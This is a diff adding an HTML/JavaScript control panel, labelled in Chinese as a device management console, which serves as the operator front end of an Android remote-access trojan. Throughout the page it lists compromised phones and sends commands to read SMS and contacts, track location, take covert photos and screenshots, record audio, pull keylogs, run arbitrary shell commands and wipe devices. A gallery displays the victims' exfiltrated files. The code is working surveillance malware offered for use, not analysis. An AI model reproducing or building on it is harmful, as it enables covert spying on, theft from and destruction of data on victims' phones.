@@ -1,0 +1,283 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>设备管理控制台</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; background: #1a1a1a; color: #e0e0e0; padding: 20px; }
+        .header { text-align: center; margin-bottom: 30px; }
+        .header h1 { color: #00ff88; font-size: 24px; }
+        .container { max-width: 1200px; margin: 0 auto; }
+        .card { background: #2a2a2a; border-radius: 8px; padding: 20px; margin-bottom: 20px; border: 1px solid #333; }
+        .device-list { display: grid; gap: 15px; }
+        .device-item { background: #333; padding: 15px; border-radius: 6px; cursor: pointer; transition: all 0.3s; }
+        .device-item:hover { background: #3a3a3a; transform: translateY(-2px); }
+        .device-item.active { border: 2px solid #00ff88; }
+        .device-info { display: grid; grid-template-columns: repeat(auto-fit, minmax(150px, 1fr)); gap: 10px; margin-top: 10px; }
+        .info-item { font-size: 13px; }
+        .info-label { color: #888; }
+        .info-value { color: #fff; font-weight: bold; }
+        .badge { display: inline-block; padding: 2px 8px; border-radius: 3px; font-size: 11px; margin-left: 5px; }
+        .badge.root { background: #ff4444; color: #fff; }
+        .badge.online { background: #00ff88; color: #000; }
+        .btn { padding: 10px 20px; border: none; border-radius: 5px; cursor: pointer; font-size: 14px; font-weight: bold; transition: all 0.3s; }
+        .btn-primary { background: #00ff88; color: #000; }
+        .btn-danger { background: #ff4444; color: #fff; }
+        .btn:hover { transform: translateY(-2px); box-shadow: 0 4px 12px rgba(0, 255, 136, 0.3); }
+        .command-panel { display: none; margin-top: 20px; }
+        .command-panel.show { display: block; }
+        .cmd-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(200px, 1fr)); gap: 10px; margin-top: 15px; }
+        .cmd-btn { padding: 15px; background: #333; border: 1px solid #444; border-radius: 6px; cursor: pointer; text-align: center; transition: all 0.3s; }
+        .cmd-btn:hover { background: #00ff88; color: #000; border-color: #00ff88; }
+        .cmd-input { width: 100%; padding: 10px; background: #222; border: 1px solid #444; border-radius: 5px; color: #fff; margin-top: 10px; font-family: monospace; }
+        .output { background: #000; padding: 15px; border-radius: 5px; margin-top: 15px; max-height: 300px; overflow-y: auto; font-family: monospace; font-size: 12px; white-space: pre-wrap; }
+        .refresh-btn { position: fixed; bottom: 20px; right: 20px; }
+        .file-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(160px, 1fr)); gap: 12px; }
+        .file-item { background: #333; border: 1px solid #444; border-radius: 6px; padding: 8px; text-align: center; cursor: pointer; transition: all 0.3s; }
+        .file-item:hover { border-color: #00ff88; transform: translateY(-2px); }
+        .file-thumb { width: 100%; height: 100px; object-fit: cover; border-radius: 4px; background: #222; display: block; }
+        .file-icon { width: 100%; height: 100px; display: flex; align-items: center; justify-content: center; font-size: 40px; background: #222; border-radius: 4px; }
+        .file-name { font-size: 11px; margin-top: 6px; word-break: break-all; color: #ccc; }
+        .file-meta { font-size: 10px; color: #888; margin-top: 2px; }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <h1>🎮 设备管理控制台</h1>
+        <p style="color: #888; margin-top: 10px;">在线设备: <span id="device-count">0</span></p>
+    </div>
+
+    <div class="container">
+        <div class="card">
+            <h2>📱 已连接设备</h2>
+            <div id="device-list" class="device-list" style="margin-top: 15px;">
+                <p style="color: #666; text-align: center;">等待设备连接...</p>
+            </div>
+        </div>
+
+        <div id="command-panel" class="command-panel">
+            <div class="card">
+                <h2>⚡ 命令控制 - <span id="current-device"></span></h2>
+                <div class="cmd-grid">
+                    <div class="cmd-btn" onclick="sendCommand('ping')">🏓 Ping</div>
+                    <div class="cmd-btn" onclick="showShellInput()">💻 Shell</div>
+                    <div class="cmd-btn" onclick="sendCommand('get_sms')">📧 读取短信</div>
+                    <div class="cmd-btn" onclick="sendCommand('get_contacts')">👥 通讯录</div>
+                    <div class="cmd-btn" onclick="sendCommand('get_location')">📍 定位</div>
+                    <div class="cmd-btn" onclick="sendCommand('take_photo')">📷 拍照</div>
+                    <div class="cmd-btn" onclick="recordAudio()">🎤 录音</div>
+                    <div class="cmd-btn" onclick="sendCommand('get_keylog')">⌨️ 键盘记录</div>
+                    <div class="cmd-btn" onclick="sendCommand('list_files', {path: '/sdcard/'})">📂 文件列表</div>
+                    <div class="cmd-btn" onclick="sendCommand('screenshot')">📸 截屏</div>
+                    <div class="cmd-btn" onclick="sendCommand('lock_screen')">🔒 锁屏</div>
+                    <div class="cmd-btn" onclick="sendCommand('wipe_data')" style="border-color: #ff4444; color: #ff4444;">💣 恢复出厂</div>
+                </div>
+                <div id="shell-input-area" style="display: none; margin-top: 15px;">
+                    <input type="text" id="shell-command" class="cmd-input" placeholder="输入shell命令..." />
+                    <button class="btn btn-primary" onclick="execShell()" style="margin-top: 10px;">执行</button>
+                </div>
+                <div id="audio-duration-area" style="display: none; margin-top: 15px;">
+                    <input type="number" id="audio-duration" class="cmd-input" placeholder="录音时长（秒）" value="10" />
+                    <button class="btn btn-primary" onclick="execRecordAudio()" style="margin-top: 10px;">开始录音</button>
+                </div>
+                <div id="output" class="output" style="display: none;"></div>
+            </div>
+        </div>
+
+        <div class="card">
+            <h2>🖼️ 回传文件 <button class="btn btn-primary" onclick="loadFiles()" style="padding:5px 12px;font-size:12px;float:right;">刷新</button></h2>
+            <div id="file-list" class="file-grid" style="margin-top: 15px;">
+                <p style="color: #666; text-align: center;">暂无文件</p>
+            </div>
+        </div>
+
+        <!-- 图片预览弹层 -->
+        <div id="img-modal" style="display:none;position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.9);z-index:999;align-items:center;justify-content:center;flex-direction:column;">
+            <img id="img-preview" style="max-width:95%;max-height:80%;border:1px solid #444;border-radius:6px;" />
+            <div style="margin-top:15px;display:flex;gap:10px;">
+                <a id="img-download" href="#" download class="btn btn-primary" style="text-decoration:none;">⬇ 下载</a>
+                <button class="btn btn-danger" onclick="closeModal()">✕ 关闭</button>
+            </div>
+        </div>
+    </div>
+
+    <button class="btn btn-primary refresh-btn" onclick="loadDevices()">🔄 刷新</button>
+
+    <script>
+        let currentDevice = null;
+
+        async function loadDevices() {
+            try {
+                const res = await fetch('/api/devices');
+                const devices = await res.json();
+                document.getElementById('device-count').textContent = devices.length;
+
+                const list = document.getElementById('device-list');
+                if (devices.length === 0) {
+                    list.innerHTML = '<p style="color: #666; text-align: center;">等待设备连接...</p>';
+                    return;
+                }
+
+                list.innerHTML = devices.map(d => `
+                    <div class="device-item ${currentDevice === d.id ? 'active' : ''}" onclick="selectDevice('${d.id}')">
+                        <strong>${d.model}</strong>
+                        ${d.rooted ? '<span class="badge root">ROOT</span>' : ''}
+                        <span class="badge online">ONLINE</span>
+                        <div class="device-info">
+                            <div class="info-item"><span class="info-label">Android:</span> <span class="info-value">${d.android}</span></div>
+                            <div class="info-item"><span class="info-label">IP:</span> <span class="info-value">${d.ip}</span></div>
+                            <div class="info-item"><span class="info-label">最后在线:</span> <span class="info-value">${new Date(d.last_seen).toLocaleString()}</span></div>
+                            <div class="info-item"><span class="info-label">命令数:</span> <span class="info-value">${d.commands_sent}</span></div>
+                        </div>
+                    </div>
+                `).join('');
+            } catch (e) {
+                console.error('加载失败:', e);
+            }
+        }
+
+        function selectDevice(deviceId) {
+            currentDevice = deviceId;
+            document.getElementById('current-device').textContent = deviceId;
+            document.getElementById('command-panel').classList.add('show');
+            loadDevices();
+        }
+
+        async function sendCommand(action, params = {}) {
+            if (!currentDevice) return;
+            try {
+                await fetch('/api/command', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ device_id: currentDevice, action, params })
+                });
+                showOutput(`✓ 命令已下发: ${action}`);
+            } catch (e) {
+                showOutput(`✗ 发送失败: ${e.message}`);
+            }
+        }
+
+        function showShellInput() {
+            document.getElementById('shell-input-area').style.display = 'block';
+            document.getElementById('shell-command').focus();
+        }
+
+        function execShell() {
+            const cmd = document.getElementById('shell-command').value;
+            if (cmd) {
+                sendCommand('shell', { command: cmd });
+                document.getElementById('shell-command').value = '';
+            }
+        }
+
+        function recordAudio() {
+            document.getElementById('audio-duration-area').style.display = 'block';
+        }
+
+        function execRecordAudio() {
+            const duration = parseInt(document.getElementById('audio-duration').value) || 10;
+            sendCommand('record_audio', { duration });
+            document.getElementById('audio-duration-area').style.display = 'none';
+        }
+
+        function showOutput(text) {
+            const output = document.getElementById('output');
+            output.style.display = 'block';
+            output.textContent += text + '\n';
+            output.scrollTop = output.scrollHeight;
+        }
+
+        // ============ 文件预览 ============
+        async function loadFiles() {
+            try {
+                const res = await fetch('/api/uploads');
+                const files = await res.json();
+                const list = document.getElementById('file-list');
+
+                if (files.length === 0) {
+                    list.innerHTML = '<p style="color: #666; text-align: center;">暂无文件</p>';
+                    return;
+                }
+
+                // 按修改时间倒序，最新的在前
+                files.sort((a, b) => b.modified.localeCompare(a.modified));
+
+                list.innerHTML = files.map(f => {
+                    const isImage = /\.(jpg|jpeg|png|gif|webp)$/i.test(f.name);
+                    const isAudio = /\.(3gp|mp3|aac|wav|m4a)$/i.test(f.name);
+                    const sizeKB = (f.size / 1024).toFixed(1);
+
+                    let thumb;
+                    if (isImage) {
+                        thumb = `<img class="file-thumb" src="/uploads/${f.name}" loading="lazy" />`;
+                    } else if (isAudio) {
+                        thumb = `<div class="file-icon">🎤</div>`;
+                    } else {
+                        thumb = `<div class="file-icon">📄</div>`;
+                    }
+
+                    return `
+                        <div class="file-item" onclick="previewFile('${f.name}', ${isImage}, ${isAudio})">
+                            ${thumb}
+                            <div class="file-name">${f.name}</div>
+                            <div class="file-meta">${sizeKB} KB · ${new Date(f.modified).toLocaleTimeString()}</div>
+                        </div>
+                    `;
+                }).join('');
+            } catch (e) {
+                console.error('加载文件失败:', e);
+            }
+        }
+
+        function previewFile(filename, isImage, isAudio) {
+            const url = `/uploads/${filename}`;
+            if (isImage) {
+                document.getElementById('img-preview').src = url;
+                document.getElementById('img-download').href = url;
+                document.getElementById('img-download').setAttribute('download', filename);
+                document.getElementById('img-modal').style.display = 'flex';
+            } else if (isAudio) {
+                // 音频用新窗口播放（简单处理）
+                const w = window.open('', '_blank');
+                w.document.write(`<body style="background:#1a1a1a;margin:0;padding:40px;text-align:center;">
+                    <audio controls autoplay src="${url}" style="width:90%;"></audio>
+                    <p style="color:#888;font-family:monospace;">${filename}</p></body>`);
+            } else {
+                // 其他文件直接下载
+                const a = document.createElement('a');
+                a.href = url;
+                a.download = filename;
+                a.click();
+            }
+        }
+
+        function closeModal() {
+            document.getElementById('img-modal').style.display = 'none';
+            document.getElementById('img-preview').src = '';
+        }
+
+        // 点弹层背景关闭
+        document.getElementById('img-modal').onclick = function(e) {
+            if (e.target === this) closeModal();
+        };
+
+        // 截屏命令后自动刷新文件列表
+        const origSendCommand = sendCommand;
+        sendCommand = function(action, params = {}) {
+            origSendCommand(action, params);
+            if (action === 'screenshot' || action === 'take_photo' || action === 'record_audio') {
+                setTimeout(loadFiles, 3000); // 3秒后刷新，等图片传回
+                setTimeout(loadFiles, 6000); // 再刷一次保险
+            }
+        };
+
+        // 定时刷新
+        setInterval(loadDevices, 5000);
+        setInterval(loadFiles, 10000); // 文件列表10秒刷一次
+        loadDevices();
+        loadFiles();
+    </script>
+</body>
+</html>
